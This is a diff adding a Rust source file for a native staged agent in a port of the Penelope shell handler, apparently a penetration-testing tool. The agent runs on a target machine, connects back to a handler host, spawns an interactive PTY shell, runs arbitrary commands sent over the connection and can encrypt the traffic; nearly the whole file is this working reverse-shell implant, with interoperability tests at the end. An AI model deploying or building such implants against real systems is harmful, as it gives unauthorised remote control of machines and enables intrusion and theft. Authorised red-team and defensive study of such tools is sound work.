@@ -1,0 +1,678 @@
+//! Native staged agent for the Penelope Rust port (Unix targets).
+//!
+//! Deployed on the target by the handler (fetched from the built-in HTTP file
+//! server), it connects back and speaks the same TLV wire protocol as the
+//! embedded Python agent: SHELL (PTY relay with resize), EXEC ('S' and 'P'
+//! treated as shell commands) and STREAM multiplexing. With a passphrase it
+//! encrypts every record with ChaCha20-Poly1305 and derives keys with
+//! PBKDF2-HMAC-SHA256 (100k) exactly like the host, so the host auto-detects
+//! the mode from the first authenticated record.
+//!
+//! Wire handshake: the first 9 plaintext bytes are the banner `PENAGENT1`,
+//! followed by TLV frames (plain, or each wrapped in an encrypted record).
+
+use std::io::{Read, Write};
+use std::net::TcpStream;
+use std::os::unix::io::{AsRawFd, RawFd};
+
+use chacha20poly1305::aead::{Aead, KeyInit};
+use chacha20poly1305::ChaCha20Poly1305;
+use sha2::Sha256;
+
+/// Banner sent once in plaintext before any framing.
+const BANNER: &[u8] = b"PENAGENT1";
+/// TLV frame types (must match host `pty/messenger.rs`).
+const TYPE_SHELL: u8 = 0x01;
+const TYPE_RESIZE: u8 = 0x02;
+const TYPE_EXEC: u8 = 0x03;
+const TYPE_STREAM: u8 = 0x04;
+/// Stream id width.
+const STREAM_BYTES: usize = 2;
+/// Maximum frame payload (matches host).
+const MAX_PAYLOAD: usize = 65534;
+/// Network buffer size (matches host default).
+const NET_BUF_SIZE: usize = 32768;
+
+// ---------------------------------------------------------------------
+// Encryption (identical wire format to host crypto.rs)
+// ---------------------------------------------------------------------
+
+struct Cipher {
+    aead: ChaCha20Poly1305,
+}
+
+impl Cipher {
+    /// PBKDF2-HMAC-SHA256 (100k), first 32 bytes are the AEAD key.
+    fn new(passphrase: &str, salt: &[u8]) -> Self {
+        let mut out = [0u8; 64];
+        pbkdf2::pbkdf2_hmac::<Sha256>(passphrase.as_bytes(), salt, 100_000, &mut out);
+        let mut key = [0u8; 32];
+        key.copy_from_slice(&out[..32]);
+        Cipher {
+            aead: ChaCha20Poly1305::new((&key).into()),
+        }
+    }
+
+    /// Encrypt into a wire record: `u32 BE total | nonce(12) | ct||tag(16)`.
+    fn seal(&self, frame: &[u8]) -> Vec<u8> {
+        let mut nonce = [0u8; 12];
+        if getrandom::getrandom(&mut nonce).is_err() {
+            return Vec::new();
+        }
+        let ct = match self.aead.encrypt((&nonce).into(), frame) {
+            Ok(ct) => ct,
+            Err(_) => return Vec::new(),
+        };
+        let total = (12 + ct.len()) as u32;
+        let mut out = Vec::with_capacity(4 + total as usize);
+        out.extend_from_slice(&total.to_be_bytes());
+        out.extend_from_slice(&nonce);
+        out.extend_from_slice(&ct);
+        out
+    }
+
+    /// Decrypt one record (without the 4-byte length prefix).
+    fn open(&self, record: &[u8]) -> Option<Vec<u8>> {
+        if record.len() < 12 + 16 {
+            return None;
+        }
+        self.aead
+            .decrypt((&record[..12]).into(), &record[12..])
+            .ok()
+    }
+}
+
+// ---------------------------------------------------------------------
+// TLV framing (with byte-wise resync like the Python messenger)
+// ---------------------------------------------------------------------
+
+struct Messenger {
+    buf: Vec<u8>,
+}
+
+struct Frame {
+    kind: u8,
+    data: Vec<u8>,
+}
+
+impl Messenger {
+    fn new() -> Self {
+        Messenger { buf: Vec::new() }
+    }
+
+    fn encode(kind: u8, data: &[u8]) -> Vec<u8> {
+        let len = (1 + data.len()) as u16;
+        let mut out = Vec::with_capacity(2 + len as usize);
+        out.extend_from_slice(&len.to_be_bytes());
+        out.push(kind);
+        out.extend_from_slice(data);
+        out
+    }
+
+    /// Feed raw socket bytes; returns complete frames. Incomplete
+    /// header-shaped candidates do not stop the scan (a later position can
+    /// still contain a complete frame), and a candidate that never completes
+    /// while the buffer keeps growing is resynced past.
+    fn feed(&mut self, data: &[u8]) -> Vec<Frame> {
+        self.buf.extend_from_slice(data);
+        let mut frames = Vec::new();
+        let mut pos = 0usize;
+        loop {
+            if self.buf.len() < pos + 3 {
+                break;
+            }
+            let len = u16::from_be_bytes([self.buf[pos], self.buf[pos + 1]]) as usize;
+            if len == 0 || len > MAX_PAYLOAD + 1 || self.buf[pos + 2] > TYPE_STREAM {
+                pos += 1;
+                continue;
+            }
+            let total = 2 + len;
+            if self.buf.len() < pos + total {
+                // Keep scanning: a later position may hold a complete frame.
+                pos += 1;
+                continue;
+            }
+            let kind = self.buf[pos + 2];
+            let payload: Vec<u8> = self.buf[pos + 3..pos + total].to_vec();
+            pos += total;
+            frames.push(Frame {
+                kind,
+                data: payload,
+            });
+        }
+        if pos > 0 {
+            self.buf.drain(..pos);
+        }
+        // Defensive bound: no complete frame in a large buffer means garbage.
+        if frames.is_empty() && self.buf.len() > 1024 * 1024 {
+            self.buf.clear();
+        }
+        frames
+    }
+}
+
+// ---------------------------------------------------------------------
+// Exec subprocess with piped streams (like the Python agent)
+// ---------------------------------------------------------------------
+
+struct ExecProc {
+    stdin_fd: RawFd,
+    stdout_fd: RawFd,
+    stderr_fd: RawFd,
+}
+
+impl ExecProc {
+    /// Fork `sh -c cmd` with pipes wired to the three stream fds.
+    fn spawn(cmd: &[u8], stdin_id: &[u8], stdout_id: &[u8], stderr_id: &[u8]) -> Option<Self> {
+        let (in_r, in_w) = pipe_pair()?;
+        let (out_r, out_w) = pipe_pair()?;
+        let (err_r, err_w) = pipe_pair()?;
+        match unsafe { libc::fork() } {
+            -1 => None,
+            0 => unsafe {
+                libc::dup2(in_r, 0);
+                libc::dup2(out_w, 1);
+                libc::dup2(err_w, 2);
+                for fd in [in_w, out_r, err_r] {
+                    libc::close(fd);
+                }
+                let c_cmd = CStringArg::from_bytes(cmd);
+                let sh = std::ffi::CString::new("/bin/sh").expect("nul");
+                let a0 = std::ffi::CString::new("sh").expect("nul");
+                let a1 = std::ffi::CString::new("-c").expect("nul");
+                libc::execl(
+                    sh.as_ptr(),
+                    a0.as_ptr(),
+                    a1.as_ptr(),
+                    c_cmd.0,
+                    std::ptr::null::<libc::c_char>(),
+                );
+                libc::_exit(1);
+            },
+            pid => {
+                let _ = pid;
+                #[allow(clippy::manual_c_str_literals)]
+                unsafe {
+                    libc::close(in_r);
+                    libc::close(out_w);
+                    libc::close(err_w);
+                }
+                let _ = (stdin_id, stdout_id, stderr_id);
+                Some(ExecProc {
+                    stdin_fd: in_w,
+                    stdout_fd: out_r,
+                    stderr_fd: err_r,
+                })
+            }
+        }
+    }
+
+    fn close_stdin(&self) {
+        unsafe {
+            libc::close(self.stdin_fd);
+        }
+    }
+}
+
+struct CStringArg(*const libc::c_char);
+
+impl CStringArg {
+    /// Build a NUL-terminated C string from bytes (no allocation runtime).
+    fn from_bytes(bytes: &[u8]) -> Self {
+        let mut v = bytes.to_vec();
+        v.push(0);
+        let boxed = v.into_boxed_slice();
+        CStringArg(Box::leak(boxed).as_ptr() as *const libc::c_char)
+    }
+}
+
+fn pipe_pair() -> Option<(RawFd, RawFd)> {
+    let mut fds = [0 as libc::c_int; 2];
+    if unsafe { libc::pipe(fds.as_mut_ptr()) } != 0 {
+        return None;
+    }
+    Some((fds[0], fds[1]))
+}
+
+fn set_nonblock(fd: RawFd) {
+    unsafe {
+        let flags = libc::fcntl(fd, libc::F_GETFL);
+        if flags >= 0 {
+            libc::fcntl(fd, libc::F_SETFL, flags | libc::O_NONBLOCK);
+        }
+    }
+}
+
+// ---------------------------------------------------------------------
+// Main event loop
+// ---------------------------------------------------------------------
+
+fn run(host: &str, port: u16, key: Option<&str>, salt: &[u8]) -> Result<(), String> {
+    let stream = TcpStream::connect((host, port)).map_err(|e| e.to_string())?;
+    stream.set_nodelay(true).ok();
+    let _ = stream.set_nonblocking(true);
+    let mut sock = stream;
+
+    let cipher = key.map(|pass| Cipher::new(pass, salt));
+    // Handshake banner goes out in plaintext before any framing.
+    if sock.write_all(BANNER).is_err() {
+        return Err("banner send failed".to_string());
+    }
+
+    // PTY master + child shell.
+    let shell = std::env::var("SHELL").unwrap_or_else(|_| "/bin/sh".to_string());
+    let mut shell_c = shell.into_bytes();
+    shell_c.push(0);
+    let mut sh_arg = b"-i\0".to_vec();
+    let _ = &mut sh_arg;
+    let master: RawFd;
+    let child_pid: libc::pid_t;
+    unsafe {
+        let mut m: RawFd = -1;
+        let mut s: RawFd = -1;
+        if libc::openpty(
+            &mut m,
+            &mut s,
+            std::ptr::null_mut(),
+            std::ptr::null_mut(),
+            std::ptr::null_mut(),
+        ) != 0
+        {
+            return Err("openpty failed".to_string());
+        }
+        match libc::fork() {
+            -1 => return Err("fork failed".to_string()),
+            0 => {
+                libc::close(m);
+                libc::setsid();
+                libc::ioctl(s, libc::TIOCSCTTY, 0);
+                libc::dup2(s, 0);
+                libc::dup2(s, 1);
+                libc::dup2(s, 2);
+                if s > 2 {
+                    libc::close(s);
+                }
+                let shell_cstr =
+                    std::ffi::CString::new(shell_c.clone()).expect("shell path with nul");
+                let shell_ptr = shell_cstr.as_ptr();
+                let dash_i = std::ffi::CString::new("-i").expect("nul");
+                libc::execl(
+                    shell_ptr,
+                    shell_ptr,
+                    dash_i.as_ptr(),
+                    std::ptr::null::<libc::c_char>(),
+                );
+                libc::_exit(1);
+            }
+            pid => {
+                child_pid = pid;
+                libc::close(s);
+                master = m;
+            }
+        }
+    }
+    set_nonblock(master);
+    #[allow(clippy::manual_c_str_literals)]
+    unsafe {
+        libc::signal(libc::SIGCHLD, libc::SIG_IGN);
+        libc::signal(libc::SIGINT, libc::SIG_IGN);
+        libc::signal(libc::SIGQUIT, libc::SIG_IGN);
+    }
+    let _ = child_pid;
+
+    // Initial prompt as the first SHELL frame.
+    let mut out: Vec<u8> = Vec::new();
+    {
+        let prompt = format!("{}@penelope-rs-agent:{} ", whoami_short(), host);
+        out.extend_from_slice(&wire(
+            &cipher,
+            Messenger::encode(TYPE_SHELL, prompt.as_bytes()),
+        ));
+    }
+
+    let mut msgr = Messenger::new();
+    let mut sock_in = Vec::new();
+    let mut record_buf = Vec::new();
+    // exec procs: keyed by (stdout fd, stderr fd) triplets.
+    let mut procs: Vec<ExecProc> = Vec::new();
+    let mut proc_streams: Vec<([u8; 2], [u8; 2], [u8; 2])> = Vec::new();
+
+    loop {
+        // Drain pending socket writes first.
+        if !out.is_empty() {
+            match sock.write(&out) {
+                Ok(n) => {
+                    out.drain(..n);
+                }
+                Err(ref e) if e.kind() == std::io::ErrorKind::WouldBlock => {}
+                Err(_) => return Err("socket write failed".to_string()),
+            }
+        }
+        let mut fds: Vec<(RawFd, u16)> = vec![(sock.as_raw_fd(), 0), (master, 1)];
+        for p in &procs {
+            fds.push((p.stdout_fd, 2));
+            fds.push((p.stderr_fd, 3));
+        }
+        let mut pollfds: Vec<libc::pollfd> = fds
+            .iter()
+            .map(|(fd, _)| libc::pollfd {
+                fd: *fd,
+                events: libc::POLLIN,
+                revents: 0,
+            })
+            .collect();
+        let n = unsafe { libc::poll(pollfds.as_mut_ptr(), pollfds.len() as libc::nfds_t, 200) };
+        if n < 0 {
+            continue;
+        }
+        for pfd in &pollfds {
+            if pfd.revents & libc::POLLIN == 0 {
+                continue;
+            }
+            if pfd.fd == sock.as_raw_fd() {
+                let mut buf = [0u8; NET_BUF_SIZE];
+                match sock.read(&mut buf) {
+                    Ok(0) => return Err("connection closed".to_string()),
+                    Ok(n) => {
+                        if let Some(cipher) = cipher.as_ref() {
+                            record_buf.extend_from_slice(&buf[..n]);
+                            // Extract length-prefixed records and decrypt.
+                            loop {
+                                if record_buf.len() < 4 {
+                                    break;
+                                }
+                                let total = u32::from_be_bytes([
+                                    record_buf[0],
+                                    record_buf[1],
+                                    record_buf[2],
+                                    record_buf[3],
+                                ]) as usize;
+                                if !(12 + 16..=4 * 1024 * 1024).contains(&total) {
+                                    record_buf.clear();
+                                    break;
+                                }
+                                if record_buf.len() < 4 + total {
+                                    break;
+                                }
+                                let record: Vec<u8> = record_buf.drain(..4 + total).collect();
+                                if let Some(frame) = cipher.open(&record[4..]) {
+                                    sock_in.extend_from_slice(&frame);
+                                } else {
+                                    return Err("record decrypt failed".to_string());
+                                }
+                            }
+                        } else {
+                            sock_in.extend_from_slice(&buf[..n]);
+                        }
+                    }
+                    Err(ref e) if e.kind() == std::io::ErrorKind::WouldBlock => {}
+                    Err(_) => return Err("socket read failed".to_string()),
+                }
+            } else if pfd.fd == master {
+                let mut buf = [0u8; NET_BUF_SIZE];
+                match unsafe {
+                    libc::read(master, buf.as_mut_ptr() as *mut libc::c_void, buf.len())
+                } {
+                    n if n > 0 => {
+                        let data = buf[..n as usize].to_vec();
+                        out.extend_from_slice(&wire(&cipher, Messenger::encode(TYPE_SHELL, &data)));
+                    }
+                    _ => return Err("pty closed".to_string()),
+                }
+            } else {
+                // Exec stream output.
+                let mut buf = [0u8; NET_BUF_SIZE];
+                let n =
+                    unsafe { libc::read(pfd.fd, buf.as_mut_ptr() as *mut libc::c_void, buf.len()) };
+                if n > 0 {
+                    let data = buf[..n as usize].to_vec();
+                    // Find which proc this fd belongs to.
+                    for (proc_i, p) in procs.iter().enumerate() {
+                        let is_out = p.stdout_fd == pfd.fd;
+                        let is_err = p.stderr_fd == pfd.fd;
+                        if is_out || is_err {
+                            if let Some((_, out_id, err_id)) = proc_streams.get(proc_i).cloned() {
+                                let id = if is_out { out_id } else { err_id };
+                                let mut frame = Vec::with_capacity(STREAM_BYTES + data.len());
+                                frame.extend_from_slice(&id);
+                                frame.extend_from_slice(&data);
+                                out.extend_from_slice(&wire(
+                                    &cipher,
+                                    Messenger::encode(TYPE_STREAM, &frame),
+                                ));
+                            }
+                        }
+                    }
+                } else {
+                    // EOF on this pipe: mark closed by removing fd.
+                    for p in procs.iter_mut() {
+                        if p.stdout_fd == pfd.fd {
+                            p.stdout_fd = -1;
+                        }
+                        if p.stderr_fd == pfd.fd {
+                            p.stderr_fd = -1;
+                        }
+                    }
+                }
+            }
+        }
+
+        // Process decoded frames.
+        let incoming = std::mem::take(&mut sock_in);
+        for frame in msgr.feed(&incoming) {
+            match frame.kind {
+                TYPE_SHELL => {
+                    if frame.data.is_empty() {
+                        return Err("remote close".to_string());
+                    }
+                    out.extend_from_slice(&wire(
+                        &cipher,
+                        Messenger::encode(TYPE_SHELL, &frame.data),
+                    ));
+                    unsafe {
+                        libc::write(
+                            master,
+                            frame.data.as_ptr() as *const libc::c_void,
+                            frame.data.len(),
+                        );
+                    }
+                }
+                TYPE_RESIZE => {
+                    if frame.data.len() >= 4 {
+                        let rows = u16::from_be_bytes([frame.data[0], frame.data[1]]) as u32;
+                        let cols = u16::from_be_bytes([frame.data[2], frame.data[3]]) as u32;
+                        let ws = libc::winsize {
+                            ws_row: rows as u16,
+                            ws_col: cols as u16,
+                            ws_xpixel: 0,
+                            ws_ypixel: 0,
+                        };
+                        unsafe {
+                            libc::ioctl(master, libc::TIOCSWINSZ, &ws);
+                        }
+                    }
+                }
+                TYPE_EXEC => {
+                    if frame.data.len() < 1 + STREAM_BYTES * 3 {
+                        continue;
+                    }
+                    let kind = frame.data[0];
+                    let stdin_id = [frame.data[1], frame.data[2]];
+                    let stdout_id = [frame.data[3], frame.data[4]];
+                    let stderr_id = [frame.data[5], frame.data[6]];
+                    let cmd = &frame.data[1 + STREAM_BYTES * 3..];
+                    match ExecProc::spawn(cmd, &stdin_id, &stdout_id, &stderr_id) {
+                        Some(p) => {
+                            procs.push(p);
+                            proc_streams.push((stdin_id, stdout_id, stderr_id));
+                            // Close stdin immediately for one-shot commands.
+                            if kind == b'S' || kind == b'P' {
+                                let i = procs.len() - 1;
+                                procs[i].close_stdin();
+                                procs[i].stdin_fd = -1;
+                            }
+                        }
+                        None => {
+                            for id in [stdout_id, stderr_id] {
+                                let mut frame = Vec::with_capacity(STREAM_BYTES);
+                                frame.extend_from_slice(&id);
+                                out.extend_from_slice(&wire(
+                                    &cipher,
+                                    Messenger::encode(TYPE_STREAM, &frame),
+                                ));
+                            }
+                        }
+                    }
+                }
+                TYPE_STREAM => {
+                    if frame.data.len() < STREAM_BYTES {
+                        continue;
+                    }
+                    let id = [frame.data[0], frame.data[1]];
+                    let _ = id;
+                    let data = &frame.data[STREAM_BYTES..];
+                    if let Some(p) = proc_streams
+                        .iter()
+                        .position(|(sin, _, _)| *sin == id)
+                        .and_then(|i| procs.get_mut(i))
+                    {
+                        if p.stdin_fd >= 0 {
+                            if data.is_empty() {
+                                p.close_stdin();
+                                p.stdin_fd = -1;
+                            } else {
+                                unsafe {
+                                    libc::write(
+                                        p.stdin_fd,
+                                        data.as_ptr() as *const libc::c_void,
+                                        data.len(),
+                                    );
+                                }
+                            }
+                        }
+                    }
+                }
+                _ => {}
+            }
+        }
+        // Reap procs whose stdout and stderr are both closed.
+        let mut i = 0;
+        while i < procs.len() {
+            if procs[i].stdout_fd < 0 && procs[i].stderr_fd < 0 {
+                procs.remove(i);
+                proc_streams.remove(i);
+            } else {
+                i += 1;
+            }
+        }
+    }
+}
+
+/// Wrap a frame in an encrypted record when a cipher is configured.
+fn wire(cipher: &Option<Cipher>, frame: Vec<u8>) -> Vec<u8> {
+    match cipher {
+        Some(c) => c.seal(&frame),
+        None => frame,
+    }
+}
+
+fn whoami_short() -> String {
+    unsafe {
+        let uid = libc::getuid();
+        if uid == 0 {
+            "root".to_string()
+        } else {
+            "user".to_string()
+        }
+    }
+}
+
+fn main() {
+    let args: Vec<String> = std::env::args().collect();
+    if args.len() < 3 {
+        eprintln!("usage: penelope-agent <host> <port> [passphrase] [salt-hex]");
+        std::process::exit(2);
+    }
+    let host = args[1].clone();
+    let port: u16 = args[2].parse().unwrap_or_else(|_| {
+        eprintln!("invalid port");
+        std::process::exit(2);
+    });
+    let key = args.get(3).cloned();
+    let salt = args
+        .get(4)
+        .map(|hex| {
+            let mut out = Vec::new();
+            let bytes = hex.as_bytes();
+            let mut i = 0;
+            while i + 1 < bytes.len() {
+                let hi = (bytes[i] as char).to_digit(16).unwrap_or(0) as u8;
+                let lo = (bytes[i + 1] as char).to_digit(16).unwrap_or(0) as u8;
+                out.push((hi << 4) | lo);
+                i += 2;
+            }
+            out
+        })
+        .unwrap_or_else(|| vec![0u8; 16]);
+    if let Err(e) = run(&host, port, key.as_deref(), &salt) {
+        eprintln!("agent: {e}");
+        std::process::exit(1);
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn tlv_roundtrip() {
+        let frame = Messenger::encode(TYPE_SHELL, b"prompt$ ");
+        let mut m = Messenger::new();
+        let frames = m.feed(&frame);
+        assert_eq!(frames.len(), 1);
+        assert_eq!(frames[0].kind, TYPE_SHELL);
+        assert_eq!(frames[0].data, b"prompt$ ");
+    }
+
+    #[test]
+    fn tlv_resyncs_on_garbage() {
+        let mut m = Messenger::new();
+        let mut data = vec![0xde, 0xad, 0xbe];
+        data.extend_from_slice(&Messenger::encode(TYPE_SHELL, b"ok"));
+        let frames = m.feed(&data);
+        assert_eq!(frames.len(), 1);
+        assert_eq!(frames[0].data, b"ok");
+    }
+
+    #[test]
+    fn interop_with_host_cipher() {
+        // Agent seal -> host FrameDecoder (penelope-core crypto).
+        let salt = b"salt-salt-salt-16";
+        let agent = Cipher::new("pass", salt);
+        let wire = agent.seal(&Messenger::encode(TYPE_SHELL, b"hello"));
+        let keys = penelope_core::crypto::KeySet::new("pass", salt);
+        let mut dec = penelope_core::crypto::FrameDecoder::default();
+        let frames = dec.feed(&keys, &wire);
+        assert_eq!(frames.len(), 1);
+        assert_eq!(frames[0], Messenger::encode(TYPE_SHELL, b"hello"));
+        assert_eq!(dec.mode, Some(penelope_core::crypto::Mode::Aead));
+    }
+
+    #[test]
+    fn interop_host_to_agent() {
+        // Host encrypt_frame -> agent open.
+        let salt = b"another-salt-16b";
+        let keys = penelope_core::crypto::KeySet::new("pw2", salt);
+        let wire = keys
+            .cipher(penelope_core::crypto::Mode::Aead)
+            .encrypt_frame(&Messenger::encode(TYPE_STREAM, &[0, 1, b'x']));
+        let agent = Cipher::new("pw2", salt);
+        let frame = agent.open(&wire[4..]).expect("agent decrypt");
+        assert_eq!(frame, Messenger::encode(TYPE_STREAM, &[0, 1, b'x']));
+    }
+
+    #[test]
+    fn banner_matches_host() {
+        assert_eq!(BANNER, penelope_core::session::NATIVE_BANNER);
+    }
+}
